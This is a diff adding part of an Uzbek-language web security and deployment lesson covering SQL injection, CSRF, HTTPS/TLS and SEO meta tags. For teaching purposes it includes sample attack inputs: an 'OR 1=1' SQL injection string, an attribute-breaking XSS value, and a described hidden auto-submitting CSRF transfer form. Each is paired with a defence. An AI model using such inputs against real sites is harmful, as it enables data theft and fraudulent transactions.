+    w.querySelector('.m15-go').addEventListener('click',kir);
+    show();
+  })();
+  </script>
+
+  <h3>SQL injection’dan himoya: prepared statements</h3>
+  <p>Yechim — so‘rov <b>shabloni</b> va <b>ma’lumot</b>ni alohida yuborish. Ma’lumotlar bazasi avval shablonni kompilyatsiya qiladi, so‘ng <code>?</code> o‘rniga qiymatni faqat <b>ma’lumot</b> sifatida qo‘yadi. Endi qo‘shtirnoq qanchalik ko‘p bo‘lmasin, u so‘rov tuzilishini o‘zgartira olmaydi. 13-ma’ruzada PDO bilan ulanishni ko‘rgansiz — xavfsiz kirish kodi shunday:</p>
+  <pre class="code"><span class="code-cap">login.php — ✓ XAVFSIZ (PDO)</span>$st = $pdo-&gt;<span class="tb">prepare</span>(<span class="ts">'SELECT id, login, parol_hash FROM users WHERE login = ?'</span>);
+$st-&gt;<span class="tb">execute</span>([$_POST[<span class="ts">'login'</span>]]);
+$user = $st-&gt;<span class="tb">fetch</span>();
+
+<span class="tk">if</span> ($user &amp;&amp; <span class="tb">password_verify</span>($_POST[<span class="ts">'parol'</span>], $user[<span class="ts">'parol_hash'</span>])) {
+    <span class="tb">session_regenerate_id</span>(<span class="tk">true</span>);
+    $_SESSION[<span class="ts">'uid'</span>] = $user[<span class="ts">'id'</span>];
+} <span class="tk">else</span> {
+    $xato = <span class="ts">'Login yoki parol noto‘g‘ri'</span>;   <span class="tc">// qaysi biri xatoligini aytmaymiz</span>
+}</pre>
+  <div class="callout warn"><span class="ct">Diqqat</span><p>«Qo‘shtirnoqlarni olib tashlayman» yoki <code>addslashes()</code> — ishonchli himoya emas: kodlashlar, sonli maydonlar (<code>WHERE id = $id</code>) va boshqa hiylalar bilan aylanib o‘tiladi. Yagona to‘g‘ri yo‘l — <b>parametrlangan so‘rovlar</b> + ma’lumot turini tekshirish (masalan, <code>(int)$_GET['id']</code>) + bazaga ulanuvchi foydalanuvchiga minimal huquqlar.</p></div>
+
+  <h3>3. CSRF — siz bilmagan holda yuborilgan so‘rov</h3>
+  <p>Brauzer bir xususiyatga ega: <b>bank.uz</b> ga yuborilayotgan har qanday so‘rovga — u qaysi sahifadan kelganidan qat’i nazar — bank.uz cookie’larini avtomatik qo‘shadi. Agar siz bankka kirgan bo‘lsangiz va shu payt boshqa tabda «Yutuq sizniki!» saytini ochsangiz, o‘sha sayt <b>sizning nomingizdan</b> bankka forma yubora oladi. Bu — <b>CSRF</b> (Cross-Site Request Forgery, saytlararo so‘rovni soxtalashtirish).</p>
+
+  <div class="card" id="m15-csrf">
+    <style>
+      #m15-csrf .m15-act{display:grid;grid-template-columns:repeat(3,1fr);gap:10px;margin:10px 0}
+      #m15-csrf .m15-a{padding:12px;border-radius:14px;border:2px solid var(--line);background:var(--surface);text-align:center;transition:.25s}
+      #m15-csrf .m15-a .e{font-size:1.8rem;display:block}
+      #m15-csrf .m15-a.on{border-color:var(--accent);box-shadow:0 0 0 4px rgba(var(--accent-rgb),.18);transform:translateY(-3px)}
+      #m15-csrf .m15-a.evil.on{border-color:#DC2626;box-shadow:0 0 0 4px rgba(220,38,38,.18)}
+      #m15-csrf .m15-msg{min-height:64px;padding:12px 14px;border-radius:12px;background:var(--surface-2);font-size:.95rem}
+      #m15-csrf .m15-msg code{font-size:.85rem}
+      #m15-csrf .m15-dots{display:flex;gap:6px;justify-content:center;margin-top:8px}
+      #m15-csrf .m15-dots i{width:9px;height:9px;border-radius:50%;background:var(--line-2)}
+      #m15-csrf .m15-dots i.on{background:var(--accent)}
+      @media (max-width:560px){#m15-csrf .m15-act{grid-template-columns:1fr}}
+    </style>
+    <h4 style="margin-top:0">🎬 CSRF hujumi qadamma-qadam</h4>
+    <label style="display:inline-flex;gap:6px;align-items:center;cursor:pointer"><input type="checkbox" class="m15-def"> Himoyani yoqish: <code>SameSite=Lax</code> cookie + CSRF token</label>
+    <div class="m15-act">
+      <div class="m15-a" data-k="u"><span class="e">🧑‍🎓</span><b>Siz</b><br><small>brauzer</small></div>
+      <div class="m15-a" data-k="b"><span class="e">🏦</span><b>bank.uz</b><br><small>internet-bank</small></div>
+      <div class="m15-a evil" data-k="x"><span class="e">🎁</span><b>yutuq-sovga.example</b><br><small>hujumchi sayti</small></div>
+    </div>
+    <div class="m15-msg"></div>
+    <div class="row" style="justify-content:center;margin-top:10px"><button class="btn sm m15-prev" type="button">← Orqaga</button><button class="btn sm primary m15-next" type="button">Keyingi →</button></div>
+    <div class="m15-dots"></div>
+  </div>
+  <script>
+  (function(){
+    var w=document.getElementById('m15-csrf'); if(!w) return;
+    var def=w.querySelector('.m15-def'), msg=w.querySelector('.m15-msg'), dots=w.querySelector('.m15-dots'), i=0;
+    var A=[
+      {k:['u','b'],t:'1. Siz <b>bank.uz</b> ga login va parol bilan kirasiz. Server javobida: <code>Set-Cookie: sess=7f3a…</code>. Endi brauzer bank.uz ga har bir so‘rovda shu cookie’ni qo‘shadi.'},
+      {k:['u','x'],t:'2. Telegram’da xabar: «🎉 iPhone yutdingiz! Havolani bosing». Siz (bank tabini yopmasdan) <b>yutuq-sovga.example</b> ni ochasiz.'},
+      {k:['x'],t:'3. Sahifada ko‘rinmas forma bor:<br><code>&lt;form action="https://bank.uz/otkazma" method="POST"&gt; summa=5000000, kimga=8600…hacker &lt;/form&gt;</code> va u JavaScript bilan <b>avtomatik yuboriladi</b>.'},
+      {k:['x','b'],t:'4. Brauzer so‘rovni bank.uz ga jo‘natadi va unga bank.uz cookie’sini <b>o‘zi qo‘shadi</b>: <code>Cookie: sess=7f3a…</code>.',d:'4. Brauzer so‘rovni jo‘natadi, lekin cookie <code>SameSite=Lax</code>: boshqa saytdan kelgan <b>POST</b> so‘rovga u <b>qo‘shilmaydi</b>. Bank uchun bu — mehmon so‘rovi.'},
+      {k:['b'],t:'5. ☠ Bank uchun hammasi joyida: cookie to‘g‘ri, sessiya faol → <b>5 000 000 so‘m o‘tkazildi</b>. Siz hech narsani bosmagan edingiz!',d:'5. ✅ Bank so‘rovni <b>rad etadi (403)</b>: sessiya cookie’si yo‘q va formada yashirin <code>csrf_token</code> ham yo‘q — hujumchi uni bila olmaydi, chunki token faqat bank.uz sahifalari ichida, sessiyaga bog‘lab beriladi.'}
+    ];
+    for(var j=0;j<A.length;j++){ dots.appendChild(document.createElement('i')); }
+    function r(){
+      var s=A[i]; w.querySelectorAll('.m15-a').forEach(function(a){a.classList.toggle('on',s.k.indexOf(a.getAttribute('data-k'))>=0);});
+      msg.innerHTML=(def.checked&&s.d)?s.d:s.t;
+      dots.querySelectorAll('i').forEach(function(d,n){d.classList.toggle('on',n===i);});
+    }
+    w.querySelector('.m15-next').addEventListener('click',function(){ i=(i+1)%A.length; r(); });
+    w.querySelector('.m15-prev').addEventListener('click',function(){ i=(i+A.length-1)%A.length; r(); });
+    def.addEventListener('change',r); r();
+  })();
+  </script>
+
+  <h3>CSRF’dan himoya</h3>
+  <div class="grid c3">
+    <div class="feature"><div class="ic">🎟</div><h4>CSRF token</h4><p>Har bir sessiyaga tasodifiy token beriladi va har bir formaga yashirin maydon sifatida qo‘yiladi. Server POST’da tokenni tekshiradi.</p></div>
+    <div class="feature"><div class="ic">🍪</div><h4>SameSite cookie</h4><p><code>SameSite=Lax</code> yoki <code>Strict</code> — cookie boshqa saytdan kelgan so‘rovlarga qo‘shilmaydi. Chrome atributsiz cookie’ni sukut bo‘yicha Lax deb hisoblaydi.</p></div>
+    <div class="feature"><div class="ic">🚦</div><h4>GET — faqat o‘qish</h4><p>Holatni o‘zgartiruvchi amallar (o‘chirish, o‘tkazma) hech qachon GET bilan bajarilmaydi: <code>delete.php?id=5</code> — xato.</p></div>
+  </div>
+  <pre class="code"><span class="code-cap">CSRF token — PHP’da</span><span class="tb">session_start</span>();
+<span class="tk">if</span> (<span class="tk">empty</span>($_SESSION[<span class="ts">'csrf'</span>])) {
+    $_SESSION[<span class="ts">'csrf'</span>] = <span class="tb">bin2hex</span>(<span class="tb">random_bytes</span>(<span class="tn">32</span>));   <span class="tc">// 64 belgili tasodifiy token</span>
+}
+<span class="tc">// formada:</span>
+<span class="tc">// &lt;input type="hidden" name="csrf" value="&lt;?= $_SESSION['csrf'] ?&gt;"&gt;</span>
+
+<span class="tk">if</span> ($_SERVER[<span class="ts">'REQUEST_METHOD'</span>] === <span class="ts">'POST'</span>) {
+    <span class="tk">if</span> (!<span class="tb">hash_equals</span>($_SESSION[<span class="ts">'csrf'</span>], $_POST[<span class="ts">'csrf'</span>] ?? <span class="ts">''</span>)) {
+        <span class="tb">http_response_code</span>(<span class="tn">403</span>);
+        <span class="tk">exit</span>(<span class="ts">'So‘rov rad etildi (CSRF)'</span>);
+    }
+    <span class="tc">// ... o‘tkazmani bajarish</span>
+}</pre>
+
+  <div class="w-trials" data-title="Bashorat qiling: hujum o‘tadimi?"><script type="application/json">
+  [{"t":"Sonli maydon","task":"<pre class=\"code\">$id = $_GET['id'];\n$sql = \"SELECT * FROM news WHERE id = $id\";</pre><p>URL: <code>news.php?id=5 OR 1=1</code></p>","predict":{"q":"Nima bo‘ladi?","o":["Faqat 5-yangilik chiqadi","Barcha yangiliklar chiqadi","SQL xatosi","Sahifa bo‘sh"],"a":1},"result":"<code>WHERE id = 5 OR 1=1</code> — barcha qatorlar","why":"Qo‘shtirnoq ham kerak emas: sonli maydon atrofida qo‘shtirnoq yo‘q, matn to‘g‘ridan-to‘g‘ri SQL bo‘lib ketdi.","more":"Himoya: prepared statement yoki kamida <code>$id = (int)$_GET['id'];</code>."},
+   {"t":"htmlspecialchars va atribut","task":"<pre class=\"code\">&lt;input value='&lt;?= htmlspecialchars($ism) ?&gt;'&gt;</pre><p><code>$ism</code> = <code>' onfocus='alert(1)</code></p>","predict":{"q":"PHP 8.1+ da XSS bo‘ladimi?","o":["Ha, bitta qo‘shtirnoq qochirilmaydi","Yo‘q, ' belgisi &amp;#039; ga aylanadi","PHP xato beradi","Input yo‘qoladi"],"a":1},"result":"Xavfsiz: <code>&amp;#039; onfocus=&amp;#039;alert(1)</code>","why":"PHP 8.1 dan boshlab sukut bo‘yicha bayroqlar <code>ENT_QUOTES | ENT_SUBSTITUTE</code> — bitta qo‘shtirnoq ham qochiriladi.","more":"Eski versiyalarda sukut ENT_COMPAT edi va bu kod zaif bo‘lardi. Shuning uchun <code>ENT_QUOTES</code> ni har doim aniq yozing."},
+   {"t":"HttpOnly cookie","task":"<p>Sessiya cookie’si <code>HttpOnly</code> bayrog‘i bilan o‘rnatilgan. Saytda XSS topildi va hujumchi <code>document.cookie</code> ni o‘qimoqchi.</p>","predict":{"q":"Hujumchi sessiya cookie’sini oladimi?","o":["Ha, document.cookie hammasini beradi","Yo‘q, HttpOnly cookie JS’ga ko‘rinmaydi","Faqat Firefox’da","Faqat HTTPS bo‘lsa"],"a":1},"result":"<code>document.cookie</code> da sessiya cookie’si yo‘q","why":"HttpOnly cookie faqat HTTP so‘rovlarida yuboriladi, JavaScript undan foydalana olmaydi.","more":"Lekin XSS baribir xavfli: skript sahifa nomidan so‘rovlar yubora oladi. HttpOnly — zararni kamaytiradi, XSS’ni tuzatmaydi."}]
+  </script></div>
+</section>
+
+<section class="sec" data-toc="HTTPS va TLS" data-sub="15.2-mavzu">
+  <h2>HTTPS va SSL/TLS</h2>
+  <p class="lead-p">Kafedagi bepul Wi-Fi’ga ulanib, oddiy <code>http://</code> saytga parol yozdingiz. Shu tarmoqdagi istalgan odam (yoki routerning o‘zi) trafikni ko‘rib, parolni <b>ochiq matnda</b> o‘qiy oladi. HTTPS aynan shu muammoni hal qiladi.</p>
+
+  <div class="callout def"><span class="ct">Ta’rif</span><p><strong>HTTPS</strong> (HTTP Secure) — HTTP protokolining <strong>TLS</strong> (Transport Layer Security) shifrlangan kanali ustida ishlashi. <strong>SSL</strong> (Secure Sockets Layer) — TLS’ning eskirgan va xavfsiz emas deb tan olingan avlodi; bugun barcha SSL versiyalari o‘chirilgan, lekin «SSL sertifikati» iborasi odat bo‘yicha saqlanib qolgan. Hozir amaldagi versiyalar — TLS 1.2 va TLS 1.3.</p></div>
+
+  <div class="grid c3">
+    <div class="feature"><div class="ic">🙈</div><h4>Maxfiylik</h4><p>Trafik shifrlangan: Wi-Fi egasi ham, provayder ham parol va karta raqamini ko‘ra olmaydi.</p></div>
+    <div class="feature"><div class="ic">🧷</div><h4>Yaxlitlik</h4><p>Ma’lumot yo‘lda o‘zgartirilsa (masalan, sahifaga reklama qo‘shilsa), brauzer buni sezadi va ulanishni uzadi.</p></div>
+    <div class="feature"><div class="ic">🪪</div><h4>Haqiqiylik</h4><p>Sertifikat siz haqiqatan <b>my.gov.uz</b> bilan gaplashayotganingizni, soxta nusxa bilan emasligini tasdiqlaydi.</p></div>
+  </div>
+
+  <h3>Ikki turdagi shifrlash birgalikda</h3>
+  <p>TLS ikki xil kriptografiyani birlashtiradi. <b>Asimmetrik</b> (ochiq/yopiq kalit juftligi) shifrlash sekin, lekin begona odam bilan xavfsiz «tanishish» imkonini beradi: kalit almashuvi va sertifikat imzosi shu bilan qilinadi. <b>Simmetrik</b> shifrlash (masalan, AES) juda tez — tanishuvdan keyin barcha ma’lumot shu bilan, ikki tomon kelishib olgan <b>umumiy sessiya kaliti</b> bilan shifrlanadi.</p>
+  <div class="table-wrap"><div class="cap">15.3-jadval. TLS’dagi vazifalar taqsimoti</div>
+  <table><thead><tr><th>Vazifa</th><th>Mexanizm</th><th>Misol algoritmlar</th></tr></thead><tbody>
+    <tr><td>Umumiy kalitni kelishib olish</td><td>Diffie–Hellman kalit almashuvi</td><td>ECDHE (X25519)</td></tr>
+    <tr><td>Server haqiqiyligini isbotlash</td><td>Sertifikat + raqamli imzo</td><td>RSA, ECDSA</td></tr>
+    <tr><td>Ma’lumotni shifrlash va yaxlitligini tekshirish</td><td>Simmetrik AEAD shifr</td><td>AES-GCM, ChaCha20-Poly1305</td></tr>
+  </tbody></table></div>
+
+  <h3>TLS 1.3 «qo‘l siqishi» (handshake)</h3>
+  <p>HTTPS sahifa ochilishidan oldin brauzer va server bir necha xabar almashib, shifr va kalitlarni kelishib oladi. TLS 1.3 da buning uchun bor-yo‘g‘i <b>bitta borib-kelish</b> (1-RTT) yetadi (TLS 1.2 da ikkita edi). Quyidagi animatsiyada qadamlarni kuzating, so‘ng manzil satridagi 🔒 belgisini bosib, sertifikatni «ochib» ko‘ring.</p>
+
+  <div class="card" id="m15-tls">
+    <style>
+      #m15-tls .m15-bw{border:1px solid var(--line-2);border-radius:14px;overflow:hidden;background:var(--bg-2);margin-bottom:12px}
+      #m15-tls .m15-bar{display:flex;align-items:center;gap:8px;padding:8px 12px;background:var(--surface-2);font:13px var(--f-mono)}
+      #m15-tls .m15-lock{cursor:pointer;border:0;background:var(--surface);border-radius:8px;padding:3px 8px;font:inherit;color:var(--text)}
+      #m15-tls .m15-url{flex:1;background:var(--surface);border-radius:8px;padding:3px 10px;border:1px solid var(--line);color:var(--text-2)}
+      #m15-tls .m15-warn{color:var(--bad);font-weight:700}
+      #m15-tls .m15-cert{display:none;padding:12px 14px;font-size:.9rem;border-top:1px solid var(--line)}
+      #m15-tls .m15-cert.on{display:block}
+      #m15-tls .m15-cert dl{display:grid;grid-template-columns:150px 1fr;gap:4px 10px;margin:6px 0}
+      #m15-tls .m15-cert dt{color:var(--muted)}#m15-tls .m15-cert dd{margin:0;font-family:var(--f-mono);word-break:break-all}
+      #m15-tls .m15-chain{display:flex;flex-wrap:wrap;gap:6px;align-items:center;font-size:.85rem}
+      #m15-tls .m15-chain span{padding:3px 9px;border-radius:999px;border:1px solid var(--line-2);background:var(--surface)}
+      #m15-tls .m15-hs{display:grid;grid-template-columns:110px 1fr 110px;gap:8px;align-items:center}
+      #m15-tls .m15-node{text-align:center;padding:10px 6px;border-radius:12px;border:1px solid var(--line-2);background:var(--surface);font-weight:700}
+      #m15-tls .m15-node span{display:block;font-size:1.6rem}
+      #m15-tls .m15-wire{position:relative;height:60px;border-bottom:2px dashed var(--line-2)}
+      #m15-tls .m15-pkt{position:absolute;bottom:6px;left:0;padding:4px 9px;border-radius:9px;font:600 12px var(--f-mono);background:var(--accent);color:#fff;white-space:nowrap;transition:left .9s ease}
+      #m15-tls .m15-pkt.enc{background:#059669}
+      #m15-tls .m15-txt{margin-top:10px;padding:10px 12px;border-radius:12px;background:var(--surface-2);min-height:48px;font-size:.94rem}
+      @media (max-width:560px){#m15-tls .m15-hs{grid-template-columns:70px 1fr 70px}#m15-tls .m15-cert dl{grid-template-columns:1fr}}
+    </style>
+    <h4 style="margin-top:0">🔒 Brauzer ichidagi brauzer: HTTPS laboratoriyasi</h4>
+    <div class="m15-bw">
+      <div class="m15-bar"><button class="m15-lock" type="button" title="Sertifikat">🔒</button><span class="m15-url">https://portal.univer.uz/kirish</span><label style="font-size:12px;display:inline-flex;gap:4px;align-items:center;cursor:pointer"><input type="checkbox" class="m15-http"> http</label></div>
+      <div class="m15-cert">
+        <b>Sertifikat (namunaviy)</b>
+        <dl><dt>Kimga berilgan (CN)</dt><dd>portal.univer.uz</dd><dt>Muqobil nomlar (SAN)</dt><dd>portal.univer.uz, www.portal.univer.uz</dd><dt>Kim bergan (CA)</dt><dd>Let’s Encrypt (oraliq CA)</dd><dt>Amal qilish muddati</dt><dd class="m15-days"></dd><dt>Ochiq kalit</dt><dd>ECDSA P-256</dd><dt>Barmoq izi (SHA-256)</dt><dd>3A:9F:C1:…:7B:04 (namuna)</dd></dl>
+        <div class="m15-chain"><span>🏛 ISRG Root X1 (ildiz)</span> → <span>📜 Oraliq CA</span> → <span>🌐 portal.univer.uz</span></div>
+        <p style="margin:8px 0 0;color:var(--text-2)">Brauzer zanjirni pastdan yuqoriga tekshiradi: sayt sertifikati oraliq CA imzosi bilan, oraliq CA esa operatsion tizim/brauzer ishonadigan ildiz sertifikat bilan imzolangan bo‘lishi kerak.</p>
+      </div>
+    </div>
+    <div class="m15-hs">
+      <div class="m15-node"><span>💻</span>Brauzer</div>
+      <div class="m15-wire"><div class="m15-pkt">…</div></div>
+      <div class="m15-node"><span>🖥</span>Server</div>
+    </div>
+    <div class="m15-txt"></div>
+    <div class="row" style="justify-content:center;margin-top:10px"><button class="btn sm m15-r" type="button">↺ Boshidan</button><button class="btn sm primary m15-n" type="button">Keyingi qadam →</button></div>
+  </div>
+  <script>
+  (function(){
+    var w=document.getElementById('m15-tls'); if(!w) return;
+    var pkt=w.querySelector('.m15-pkt'), txt=w.querySelector('.m15-txt'), i=0;
+    var d=new Date(), d2=new Date(d.getTime()+90*864e5);
+    function f(x){return x.toISOString().slice(0,10);}
+    w.querySelector('.m15-days').textContent=f(d)+' → '+f(d2)+' (90 kun; avtomatik yangilanadi)';
+    var S=[
+      {to:'s',l:'ClientHello',e:false,t:'1. <b>ClientHello</b>: brauzer qo‘llab-quvvatlaydigan TLS versiyalari va shifrlar ro‘yxatini, tasodifiy sonni va o‘zining <b>kalit ulushini</b> (key share, ECDHE ochiq qismi) yuboradi. SNI maydonida qaysi saytga kirmoqchiligi yoziladi: portal.univer.uz.'},
+      {to:'c',l:'ServerHello',e:false,t:'2. <b>ServerHello</b>: server shifrni tanlaydi va o‘z kalit ulushini yuboradi. Shu daqiqadan ikkala tomon Diffie–Hellman yordamida <b>bir xil maxfiy kalitni</b> hisoblab chiqaradi — kalitning o‘zi tarmoqdan hech qachon o‘tmaydi!'},
+      {to:'c',l:'🔐 Certificate',e:true,t:'3. <b>Certificate + CertificateVerify</b> (endi shifrlangan): server sertifikatini va uning yopiq kaliti bilan qo‘yilgan imzoni yuboradi. Brauzer CA zanjirini, domen nomini va muddatni tekshiradi.'},
+      {to:'c',l:'🔐 Finished',e:true,t:'4. <b>Server Finished</b>: shu paytgacha almashilgan barcha xabarlarning «nazorat summasi». Kimdir yo‘lda biror xabarni o‘zgartirgan bo‘lsa, summa mos kelmaydi.'},
+      {to:'s',l:'🔐 Finished',e:true,t:'5. <b>Client Finished</b>: brauzer ham tasdiqlaydi. Qo‘l siqish tugadi — bor-yo‘g‘i 1 ta borib-kelish (1-RTT).'},
+      {to:'s',l:'🔐 GET /kirish',e:true,t:'6. Endi oddiy HTTP so‘rovlar (<code>GET</code>, <code>POST</code> login va parol bilan) <b>simmetrik shifr</b> (masalan, AES-GCM) bilan shifrlangan holda yuboriladi. Wi-Fi egasi faqat «portal.univer.uz bilan qandaydir shifrlangan trafik» borligini ko‘radi.'}
+    ];
+    function r(){
+      var s=S[i]; pkt.textContent=s.l; pkt.className='m15-pkt'+(s.e?' enc':'');
+      pkt.style.transition='none'; pkt.style.left=(s.to==='s'?'0%':'calc(100% - '+(pkt.offsetWidth||90)+'px)');
+      void pkt.offsetWidth; pkt.style.transition='';
+      setTimeout(function(){ pkt.style.left=(s.to==='s'?'calc(100% - '+pkt.offsetWidth+'px)':'0%'); },30);
+      txt.innerHTML=s.t;
+    }
+    w.querySelector('.m15-n').addEventListener('click',function(){ i=(i+1)%S.length; r(); });
+    w.querySelector('.m15-r').addEventListener('click',function(){ i=0; r(); });
+    var cert=w.querySelector('.m15-cert'), lock=w.querySelector('.m15-lock'), url=w.querySelector('.m15-url'), http=w.querySelector('.m15-http');
+    lock.addEventListener('click',function(){ if(http.checked){ cert.classList.add('on'); cert.innerHTML='<p class="m15-warn">⚠ Xavfsiz emas: bu ulanish shifrlanmagan.</p><p>Bu sahifaga kiritilgan parol va karta ma’lumotlari tarmoq bo‘ylab <b>ochiq matnda</b> uzatiladi. Brauzerlar parol maydoni bor HTTP sahifalarda alohida ogohlantirish chiqaradi.</p>'; } else { cert.classList.toggle('on'); } });
+    var asl=cert.innerHTML;
+    http.addEventListener('change',function(){ if(http.checked){ lock.textContent='⚠'; url.innerHTML='<span class="m15-warn">Xavfsiz emas</span> | http://portal.univer.uz/kirish'; cert.classList.remove('on'); } else { lock.textContent='🔒'; url.textContent='https://portal.univer.uz/kirish'; cert.innerHTML=asl; w.querySelector('.m15-days').textContent=f(d)+' → '+f(d2)+' (90 kun; avtomatik yangilanadi)'; cert.classList.remove('on'); } });
+    r();
+  })();
+  </script>
+
+  <div class="w-order" data-title="TLS 1.3 qo‘l siqishi tartibi" data-desc="Xabarlarni to‘g‘ri tartibga keltiring."><script type="application/json">
+  ["ClientHello: shifrlar ro‘yxati va brauzer kalit ulushi","ServerHello: tanlangan shifr va server kalit ulushi","Certificate va CertificateVerify (shifrlangan)","Server Finished","Client Finished","Shifrlangan HTTP so‘rov: GET /kirish"]
+  </script></div>
+
+  <h3>Sertifikat qayerdan olinadi?</h3>
+  <p>Sertifikatni <b>sertifikatlash markazi</b> (CA — Certificate Authority) beradi. U siz domen egasi ekaningizni tekshiradi (DV — domen tasdiqi; OV/EV — tashkilot ham tekshiriladi). <b>Let’s Encrypt</b> — bepul, avtomatlashtirilgan CA: uning sertifikatlari <b>90 kun</b> amal qiladi va <code>certbot</code> kabi ACME mijozlari ularni o‘zi yangilab turadi. Shu sabab bugun deyarli har qanday sayt, hatto kichik portfolio ham HTTPS’da bo‘lishi mumkin.</p>
+  <div class="term"><div class="tbar"><i></i><i></i><i></i><span>server: bash</span></div><pre>$ sudo apt install certbot python3-certbot-nginx
+$ sudo certbot --nginx -d univer.uz -d www.univer.uz
+Successfully received certificate.
+Certificate is saved at: /etc/letsencrypt/live/univer.uz/fullchain.pem
+$ sudo certbot renew --dry-run        # avtomatik yangilanishni sinash</pre></div>
+  <pre class="code"><span class="code-cap">nginx: HTTP → HTTPS va HSTS</span><span class="tk">server</span> {
+    <span class="tb">listen</span> <span class="tn">80</span>;
+    <span class="tb">server_name</span> univer.uz www.univer.uz;
+    <span class="tk">return</span> <span class="tn">301</span> https://$host$request_uri;      <span class="tc"># barcha HTTP so‘rovlarni HTTPS’ga</span>
+}
+<span class="tk">server</span> {
+    <span class="tb">listen</span> <span class="tn">443</span> ssl;
+    <span class="tb">server_name</span> univer.uz www.univer.uz;
+    <span class="tb">ssl_certificate</span>     /etc/letsencrypt/live/univer.uz/fullchain.pem;
+    <span class="tb">ssl_certificate_key</span> /etc/letsencrypt/live/univer.uz/privkey.pem;   <span class="tc"># yopiq kalit — sir!</span>
+    <span class="tb">ssl_protocols</span> TLSv1.2 TLSv1.3;
+    <span class="tb">add_header</span> Strict-Transport-Security <span class="ts">"max-age=31536000; includeSubDomains"</span> always;
+}</pre>
+  <div class="callout info"><span class="ct">HSTS nima?</span><p><code>Strict-Transport-Security</code> sarlavhasi brauzerga: «keyingi <code>max-age</code> soniya (bu yerda 1 yil) davomida bu saytga <b>faqat HTTPS</b> orqali kir» deydi. Foydalanuvchi manzilga <code>http://</code> yozsa ham, brauzer so‘rovni o‘zi HTTPS’ga aylantiradi — hujumchi birinchi shifrlanmagan so‘rovni ushlab qola olmaydi.</p></div>
+  <div class="callout warn"><span class="ct">Aralash kontent (mixed content)</span><p>Sahifa HTTPS’da, lekin ichidagi skript yoki rasm <code>http://</code> dan yuklansa — bu «aralash kontent». Brauzerlar HTTP skriptlarni bloklaydi, rasmlarni esa ko‘pincha avtomatik HTTPS’ga o‘tkazishga urinadi. Yechim: barcha resurslarni <code>https://</code> yoki nisbiy yo‘l (<code>/img/logo.png</code>) bilan ulang.</p></div>
+  <div class="w-tf" data-title="Tez tekshiruv: 15.2-mavzu"><script type="application/json">
+  [{"s":"HTTPS bo‘lsa, sayt XSS va SQL injection’dan ham himoyalangan bo‘ladi.","a":false,"e":"HTTPS faqat <b>uzatish kanalini</b> himoyalaydi. Ilova kodidagi zaifliklar shifrlangan kanal orqali ham ishlaydi."},
+   {"s":"TLS’da sessiya kaliti tarmoq orqali shifrlab yuboriladi.","a":false,"e":"TLS 1.3 da kalit Diffie–Hellman (ECDHE) yordamida ikki tomonda <b>alohida hisoblanadi</b> — u umuman uzatilmaydi."},
+   {"s":"Let’s Encrypt sertifikatlari 90 kun amal qiladi.","a":true,"e":"Qisqa muddat xavfsizroq; yangilash certbot bilan avtomatlashtiriladi."},
+   {"s":"🔒 belgisi sayt egasi halol ekanini kafolatlaydi.","a":false,"e":"Qulf faqat ulanish shifrlangan va domen sertifikati to‘g‘ri ekanini bildiradi. Fishing sayti ham bepul sertifikat ola oladi — domen nomini doim tekshiring!"}]
+  </script></div>
+</section>
+
+<section class="sec" data-toc="Meta teglar va sitemap" data-sub="15.3-mavzu">
+  <h2>Meta teglar, sayt xaritalari</h2>
+  <p class="lead-p">Sayt tayyor, xavfsiz — lekin uni hech kim topmasa-chi? <b>SEO</b> (Search Engine Optimization — qidiruv tizimlari uchun optimallashtirish) saytni Google va Yandex natijalarida yuqoriroq va chiroyliroq ko‘rsatish san’ati. Uning texnik poydevori — <b>meta teglar</b> va <b>sayt xaritasi</b>.</p>
+
+  <h3>Sahifa «pasporti»: &lt;head&gt; ichidagi teglar</h3>
+  <pre class="code"><span class="code-cap">index.html — &lt;head&gt;</span>&lt;<span class="tk">head</span>&gt;
+  &lt;<span class="tk">meta</span> <span class="tb">charset</span>=<span class="ts">"utf-8"</span>&gt;
+  &lt;<span class="tk">meta</span> <span class="tb">name</span>=<span class="ts">"viewport"</span> <span class="tb">content</span>=<span class="ts">"width=device-width, initial-scale=1"</span>&gt;
+  &lt;<span class="tk">title</span>&gt;Andijon osh markazi — buyurtma va yetkazib berish&lt;/<span class="tk">title</span>&gt;
+  &lt;<span class="tk">meta</span> <span class="tb">name</span>=<span class="ts">"description"</span> <span class="tb">content</span>=<span class="ts">"Andijon oshini onlayn buyurtma qiling: 40 daqiqada issiq yetkazamiz. Payme va Click orqali to‘lov."</span>&gt;
+  &lt;<span class="tk">link</span> <span class="tb">rel</span>=<span class="ts">"canonical"</span> <span class="tb">href</span>=<span class="ts">"https://osh-markazi.uz/"</span>&gt;
+  &lt;<span class="tk">meta</span> <span class="tb">name</span>=<span class="ts">"robots"</span> <span class="tb">content</span>=<span class="ts">"index, follow"</span>&gt;
+  <span class="tc">&lt;!-- Open Graph: Telegram, Facebook, WhatsApp havola kartasi --&gt;</span>
+  &lt;<span class="tk">meta</span> <span class="tb">property</span>=<span class="ts">"og:title"</span> <span class="tb">content</span>=<span class="ts">"Andijon osh markazi"</span>&gt;
+  &lt;<span class="tk">meta</span> <span class="tb">property</span>=<span class="ts">"og:description"</span> <span class="tb">content</span>=<span class="ts">"40 daqiqada issiq osh — eshigingizgacha"</span>&gt;
+  &lt;<span class="tk">meta</span> <span class="tb">property</span>=<span class="ts">"og:image"</span> <span class="tb">content</span>=<span class="ts">"https://osh-markazi.uz/og.jpg"</span>&gt;
+  &lt;<span class="tk">meta</span> <span class="tb">property</span>=<span class="ts">"og:url"</span> <span class="tb">content</span>=<span class="ts">"https://osh-markazi.uz/"</span>&gt;
+  &lt;<span class="tk">meta</span> <span class="tb">name</span>=<span class="ts">"twitter:card"</span> <span class="tb">content</span>=<span class="ts">"summary_large_image"</span>&gt;
+&lt;/<span class="tk">head</span>&gt;</pre>
+  <div class="table-wrap"><div class="cap">15.4-jadval. Asosiy meta teglar va ularning vazifasi</div>
+  <table><thead><tr><th>Teg</th><th>Vazifasi</th><th>Amaliy tavsiya</th></tr></thead><tbody>
+    <tr><td><code>&lt;title&gt;</code></td><td>Tab nomi va qidiruv natijasidagi ko‘k sarlavha</td><td>Har sahifada noyob; taxminan 50–60 belgi, kalit so‘z boshida</td></tr>
+    <tr><td><code>meta description</code></td><td>Natija ostidagi qisqa tavsif (snippet)</td><td>Taxminan 150–160 belgi; reklama emas, aniq va jozibali</td></tr>
+    <tr><td><code>meta viewport</code></td><td>Mobil qurilmada to‘g‘ri masshtab</td><td>Mobilga moslik — reytingda muhim omil</td></tr>
+    <tr><td><code>link rel="canonical"</code></td><td>Bir xil sahifaning «asosiy» manzili</td><td><code>?utm=…</code> kabi nusxalar reytingni bo‘lib yubormaydi</td></tr>
